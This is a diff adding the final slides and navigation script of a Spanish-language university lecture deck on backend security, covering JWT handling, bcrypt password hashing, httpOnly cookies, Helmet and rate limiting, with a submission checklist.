+        <td>Limita la ventana de daño si se roba.</td>
+      </tr>
+      <tr>
+        <td><strong style="color:#fca5a5">🔓 Payload</strong></td>
+        <td>Solo id + rol + exp. Sin datos sensibles.</td>
+        <td>Base64URL es legible — NO es encriptación.</td>
+      </tr>
+      <tr>
+        <td><strong style="color:#c4b5fd">🚫 Revocación</strong></td>
+        <td>JWT es stateless → no se revoca solo.</td>
+        <td>Estrategias: blacklist, tokens cortos + refresh, revocar refresh.</td>
+      </tr>
+      <tr>
+        <td><strong style="color:#fcd34d">✍️ Algoritmo</strong></td>
+        <td>HS256 mínimo. Rechazar <code>alg: none</code>.</td>
+        <td>Hay ataques que cambian el algoritmo a "none" si no validás.</td>
+      </tr>
+      <tr>
+        <td><strong style="color:#6ee7b7">🛡️ Helmet</strong></td>
+        <td><code>app.use(helmet())</code></td>
+        <td>Headers de seguridad (CSP, X-Frame-Options, HSTS) en una línea.</td>
+      </tr>
+      <tr>
+        <td><strong style="color:#fca5a5">🚦 Rate Limit</strong></td>
+        <td><code>express-rate-limit</code> en /login y /register</td>
+        <td>Evita fuerza bruta y DoS.</td>
+      </tr>
+    </tbody>
+  </table>
+</div>
+
+<!-- ═══ SLIDE 20 — CHECKLIST FINAL ═══ -->
+<div class="slide" data-i="20">
+  <div class="eyebrow">✅ Checklist</div>
+  <h2 class="stitle">Antes de entregar el TP de seguridad</h2>
+  <div class="grid g2">
+    <div class="card ani-1">
+      <div class="ci">🧂</div>
+      <div class="ct">¿Contraseñas hasheadas?</div>
+      <div class="cd">bcrypt con cost ≥ 10. Cero texto plano. Cero MD5. Comprobá la BD: solo deberías ver <code>$2b$...</code></div>
+    </div>
+    <div class="card ani-1">
+      <div class="ci">🔑</div>
+      <div class="ct">¿JWT_SECRET en .env?</div>
+      <div class="cd">Cadena larga (mínimo 32 chars). <code>.env</code> en <code>.gitignore</code>. <strong>Verificá que no esté en el repo.</strong></div>
+    </div>
+    <div class="card ani-2">
+      <div class="ci">🧱</div>
+      <div class="ct">¿Middlewares en su lugar?</div>
+      <div class="cd"><code>authenticateToken</code> antes de rutas protegidas. <code>authorizeRole</code> donde haga falta. Composable y reutilizable.</div>
+    </div>
+    <div class="card ani-2">
+      <div class="ci">📡</div>
+      <div class="ct">¿Códigos HTTP correctos?</div>
+      <div class="cd">401 sin token. 403 sin permiso. 400 datos inválidos. 201 al crear. 200 al modificar.</div>
+    </div>
+    <div class="card ani-3">
+      <div class="ci">🍪</div>
+      <div class="ct">¿Refresh en cookie httpOnly?</div>
+      <div class="cd">Con <code>httpOnly + secure + sameSite</code>. NUNCA en localStorage.</div>
+    </div>
+    <div class="card ani-3">
+      <div class="ci">🚦</div>
+      <div class="ct">¿Rate-limit en /login?</div>
+      <div class="cd">5 intentos por IP cada 15 min. Una línea con <code>express-rate-limit</code>.</div>
+    </div>
+    <div class="card ani-4">
+      <div class="ci">⏱️</div>
+      <div class="ct">¿Tokens con expiración?</div>
+      <div class="cd">Access 15 min, refresh 7 días. Verificá que <code>exp</code> esté en el payload.</div>
+    </div>
+    <div class="card ani-4">
+      <div class="ci">🎭</div>
+      <div class="ct">¿Mensajes de error genéricos?</div>
+      <div class="cd">"Credenciales inválidas" tanto si el usuario no existe como si la password es errónea.</div>
+    </div>
+  </div>
+</div>
+
+<!-- ═══ SLIDE 21 — CIERRE ═══ -->
+<div class="slide cover" data-i="21">
+  <div class="dot-bg"></div>
+  <div class="cover-badge">DDS · Seguridad Backend</div>
+  <h1 class="cover-h1" style="font-size:clamp(2rem,4.5vw,3.5rem)">¿Qué nos llevamos hoy?</h1>
+  <div class="grid g2" style="max-width:900px;margin:20px 0">
+    <div class="card"><div class="ci">🔐</div><div class="ct">Autenticación ≠ Autorización</div><div class="cd">"¿Quién sos?" (authn) vs "¿Qué podés hacer?" (authz). Dos procesos, dos middlewares.</div></div>
+    <div class="card"><div class="ci">🧂</div><div class="ct">bcrypt + salt + cost 12</div><div class="cd">Nunca texto plano. Nunca MD5. Nunca en el frontend. SIEMPRE en el servidor.</div></div>
+    <div class="card"><div class="ci">🎟️</div><div class="ct">JWT firmado, NO encriptado</div><div class="cd">Header.Payload.Signature. Base64URL — cualquiera lo lee. No metas datos sensibles.</div></div>
+    <div class="card"><div class="ci">🍪</div><div class="ct">Cookie httpOnly &gt; localStorage</div><div class="cd">Access en memoria, refresh en cookie httpOnly + secure + sameSite.</div></div>
+  </div>
+  <p class="cover-sub" style="max-width:720px">📚 <strong>Próxima clase:</strong> Helmet, CORS avanzado, validación de inputs con Zod y prevención de SQL Injection con Sequelize</p>
+  <div class="cover-pills">
+    <span class="pill pb">owasp.org/Top10</span>
+    <span class="pill pc">jwt.io</span>
+    <span class="pill pg">npmjs.com/jsonwebtoken</span>
+    <span class="pill pa">cheatsheetseries.owasp.org</span>
+  </div>
+  <div class="cover-meta">UTN FRC · DDS · 2026 · Ejercicios en el repositorio</div>
+</div>
+
+</div><!-- /deck -->
+
+<div id="nav">
+  <button id="bp">←</button>
+  <span id="snum">1 / 22</span>
+  <button id="bn">→</button>
+</div>
+
+<script>
+const slides = Array.from(document.querySelectorAll('.slide'));
+const total = slides.length;
+const bar = document.getElementById('progress');
+const num = document.getElementById('snum');
+let cur = 0;
+
+function goto(n) {
+  if (n < 0 || n >= total) return;
+  slides[cur].classList.remove('active');
+  slides[cur].classList.add('out');
+  setTimeout(() => slides[cur].classList.remove('out'), 500);
+  cur = n;
+  slides[cur].classList.add('active');
+  slides[cur].scrollTop = 0;
+  num.textContent = `${cur + 1} / ${total}`;
+  bar.style.width = `${((cur + 1) / total) * 100}%`;
+}
+
+document.getElementById('bn').onclick = () => goto(cur + 1);
+document.getElementById('bp').onclick = () => goto(cur - 1);
+
+document.addEventListener('keydown', e => {
+  if (e.key === 'ArrowRight' || e.key === ' ') { e.preventDefault(); goto(cur + 1); return; }
+  if (e.key === 'ArrowLeft')                   { e.preventDefault(); goto(cur - 1); return; }
+  const s = slides[cur];
+  const atTop    = s.scrollTop <= 0;
+  const atBottom = s.scrollTop + s.clientHeight >= s.scrollHeight - 2;
+  if (e.key === 'ArrowDown') { if (atBottom) { e.preventDefault(); goto(cur + 1); } }
+  if (e.key === 'ArrowUp')   { if (atTop)    { e.preventDefault(); goto(cur - 1); } }
+  if (e.key === 'PageDown')  { e.preventDefault(); goto(cur + 1); }
+  if (e.key === 'PageUp')    { e.preventDefault(); goto(cur - 1); }
+  if (e.key === 'Home')      { e.preventDefault(); goto(0); }
+  if (e.key === 'End')       { e.preventDefault(); goto(total - 1); }
+});
+
+let tx = 0, ty = 0;
+document.addEventListener('touchstart', e => { tx = e.touches[0].clientX; ty = e.touches[0].clientY; });
+document.addEventListener('touchend', e => {
+  const dx = tx - e.changedTouches[0].clientX;
+  const dy = ty - e.changedTouches[0].clientY;
+  if (Math.abs(dx) > 50 && Math.abs(dx) > Math.abs(dy) * 1.5) {
+    goto(dx > 0 ? cur + 1 : cur - 1);
+  }
+});
+
+/* ─── ANIMACIÓN JWT INTERACTIVA ─── */
+(function(){
+  const anatomy = document.getElementById('jwtAnatomy');
+  if (!anatomy) return;
+  const parts = ['jwtH','jwtP','jwtS'].map(id => document.getElementById(id));
+  const cards = document.querySelectorAll('.jwt-leg-card');
+
+  parts.forEach((p, i) => {
+    p.addEventListener('mouseenter', () => {
+      cards.forEach((c, j) => c.style.transform = j === i ? 'scale(1.06)' : 'scale(.95)');
+      cards.forEach((c, j) => c.style.opacity   = j === i ? '1' : '.4');
+    });
+    p.addEventListener('mouseleave', () => {
+      cards.forEach(c => { c.style.transform = 'scale(1)'; c.style.opacity = '1'; });
+    });
+  });
+})();
+
+goto(0);
+</script>
+</body>
+</html>
